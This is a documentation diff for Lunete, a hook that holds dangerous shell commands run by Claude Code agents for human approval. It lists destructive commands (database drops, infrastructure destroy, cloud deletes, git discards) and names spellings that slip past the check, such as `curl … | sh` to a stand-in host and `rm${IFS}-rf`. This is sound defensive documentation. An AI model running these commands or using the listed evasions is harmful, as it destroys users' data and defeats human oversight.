@@ -28,7 +28,7 @@ All three take `--settings FILE` if your Claude Code settings are somewhere else
 
 ## What gets held
 
-Only commands at the **danger** level, and only commands run by a shell tool: Claude Code's Bash, PowerShell and Monitor, the `` ! `` lines of a skill or slash command, and the ones listed under [Other programs](#other-programs). These ten kinds:
+Only commands at the **danger** level, and only commands run by a shell tool: Claude Code's Bash, PowerShell and Monitor, the `` ! `` lines of a skill or slash command, and the ones listed under [Other programs](#other-programs). These 29 kinds:
 
 | The command | In plain words |
 |---|---|
@@ -42,6 +42,27 @@ Only commands at the **danger** level, and only commands run by a shell tool: Cl
 | `git clean -f` (or `-fd`, `-d -f`, `--force`) | Deletes files Git isn't tracking, which may include your work. |
 | `chmod` with a mode that lets every user write: `777`, `0777`, `666`, `a+w`, `a+rwx`, `o+w`… | Lets every user on the computer change these files. |
 | `--privileged` (a container) | Gives a container full control of your computer. |
+| A database client (`psql`, `mysql`, `mariadb`, `sqlite3`, `mongosh`, `cqlsh`, `sqlcmd`, `clickhouse-client`) with `DROP`, `TRUNCATE`, `DELETE FROM`, `UPDATE … SET` or a MongoDB drop or delete | Deletes or rewrites data in a database. Lunete can't tell a test database from the real one. |
+| `dropdb`, `mysqladmin drop`, `redis-cli flushall` or `flushdb` | Deletes or rewrites data in a database. Lunete can't tell a test database from the real one. |
+| `artisan migrate:fresh`, `migrate:reset`, `db:wipe` (Laravel) | Deletes or rewrites data in a database. Lunete can't tell a test database from the real one. |
+| `rails` or `rake` `db:drop`, `db:reset`, `db:purge` | Deletes or rewrites data in a database. Lunete can't tell a test database from the real one. |
+| `manage.py flush`, `reset_db` (Django) | Deletes or rewrites data in a database. Lunete can't tell a test database from the real one. |
+| `prisma migrate reset`, `prisma db push --force-reset` or `--accept-data-loss`, `drizzle-kit push --force`, `db:drop` or `schema:drop` (Sequelize, TypeORM), `supabase db reset`, `flyway clean`, `liquibase drop-all`, `alembic downgrade base` | Deletes or rewrites data in a database. Lunete can't tell a test database from the real one. |
+| `terraform`, `tofu`, `terragrunt`: `destroy`, `apply -auto-approve` or `-destroy`, `state rm`, `workspace delete` | Destroys or changes real infrastructure without asking again. |
+| `pulumi destroy` or `stack rm`, `cdk destroy`, `vagrant destroy`, `serverless remove`, `nomad job stop -purge`, Ansible `state=absent` | Destroys or changes real infrastructure without asking again. |
+| `aws`: `s3 rm`, `s3 rb`, `s3 sync --delete`, `delete…` and `terminate…` actions | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| `gcloud`, `gsutil`, `az`, `fly`, `doctl`, `vercel`, `railway`, `wrangler`, `firebase`, `supabase`: `delete`, `destroy`, `remove`, `rm`, `rb`, `purge` | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| `heroku` `reset`, `destroy`, `delete`; `firebase …:disable`; `gh` `repo`, `release`, `secret` … `delete` | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| `kubectl delete` (not a single pod) and `kubectl drain` | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| `helm uninstall` or `delete` | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| `curl`, `wget` or `gh api` with the `DELETE` method | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| A GraphQL mutation that deletes or destroys, sent with `curl` or `gh api` | Deletes or destroys something outside this computer, such as a server, a bucket or a project. |
+| `docker compose down -v`, `docker volume rm` or `prune`, `docker system prune --volumes` | Deletes Docker volumes: the data in them, such as a database, is gone. |
+| `git restore` (not `--staged` alone) | Throws away work that isn't committed. Git can't bring it back. |
+| `git checkout -- <path>`, `git checkout .`, `git checkout -f` | Throws away work that isn't committed. Git can't bring it back. |
+| `git switch -f` or `--discard-changes`, `git stash drop` or `clear`, `git worktree remove --force` | Throws away work that isn't committed. Git can't bring it back. |
+
+**Not held, by choice or not yet:** a push to `main` or `master`, deleting a remote branch (`git push --delete`) or mirroring over it (`--mirror`, `--prune`), `git branch -D`, `rails db:schema:load`, `kubectl delete pod`, deletes written inside a command (`python -c` with `rmtree`, `find -delete`, `rsync --delete`), and anything a script does: Lunete does not read the script a command runs.
 
 The check reads a command as written and again the way the shell reads it (quotes, backslashes and line continuations taken out, and the options git takes before its subcommand, like `git -C dir`, `git --git-dir dir` or `git -P`), so `r''m -rf x` is held too. A value that comes from a command, `$(…)` or backticks, counts as one word. Known gaps: a value of such an option isn't read in full when it holds a `$(…)` with a bracket in quotes or more than five deep, an unquoted `${…}` with a space inside, an escaped quote mark together with a space, two spaces in a row after a backslash, or an escaped space right before `add`, `clean`, `push`, `reset` or a hyphen. The command is then not held. Other spellings that are not held: a download run as `. <(curl …)`, `bash < <(curl …)`, `eval "$(curl …)"` or `iex (iwr …)`, or piped through another program or word first (`curl … | gunzip | sh`, `curl … | nohup bash`); a `;` or `&` before the flag of a git command, in quotes or as in `git push 2>&1 --force`; `git.exe`; shortened PowerShell switches (`Remove-Item -r`); and flags in braces (`rm -{r,f}`). Nor are these: a git alias that hides the risky part (`git -c alias.p='push --force' p`, or one saved with `git config` first), `git push --mirror`, and a forced push set with `git -c remote.origin.push=+main`; long flags cut short (`git reset --har`, `git clean --forc`, `rm --recurs --forc`); `rm` written with a code or with `${IFS}` for its spaces (`$'\x72m' -rf x`, `rm${IFS}-rf${IFS}x`); a download with a `|` in its address (`curl 'https://x.test/?a=1|2' | sh`), one piped into a shell in brackets (`curl … | (bash)`, `curl … | { bash; }`), after a redirection (`| >log sh`), after `env` with an option that takes a value (`| env -u X sh`) or after a setting such as `A+=1` or `A=x\|y`; and a download saved to a file first and run later (`curl -o f …; sh f`). The page's risk marks (in Review and the Command decoder) read a command the same way. A command longer than 20,000 characters is held without being read, with the reason "Too long for Lunete to check": checking it would take too long, and a hook that runs out of time lets the command through.
 
@@ -171,7 +192,7 @@ Lunete reads the command an agent hands to a shell tool, not what that command g
 - **No teammate can answer for you.** The [team view](pairing-and-sync.md#team-view) doesn't show held commands, and only a browser paired with your own Lunete can allow or deny them.
 - **One computer.** The hook finds the Lunete on the same computer, on `127.0.0.1`. Nothing is sent to your phone; a page you have open there shows the wait like any other.
 - **A command that only mentions a risky one is held too.** The rules read the text of the command, not what it would do: `grep -rn "git reset --hard" docs/` is held, because the words are in it. Deny it, or run it yourself.
-- **Dangerous in other ways, not held:** the ten kinds above are a safety net, not a guarantee. A command that does the same harm in another way is not held.
+- **Dangerous in other ways, not held:** the 29 kinds above are a safety net, not a guarantee. A command that does the same harm in another way is not held.
 - **A long question line.** The waiting list shows what Claude asked and waits on. A waiting question that is followed in its session's transcript by a single line longer than 1 MiB is not listed.
 
 - **How it ended comes from the transcript.** Lunete reads it in the session's own file under `~/.claude/projects`, so it needs no second hook. A command with no result there after 24 hours stays without one, and so does one you allowed more than a day before updating to the first version that looks for it. "The same command again" is remembered until Lunete restarts. A command written into a skill has no tool call in the transcript, so its line never says how it ended.
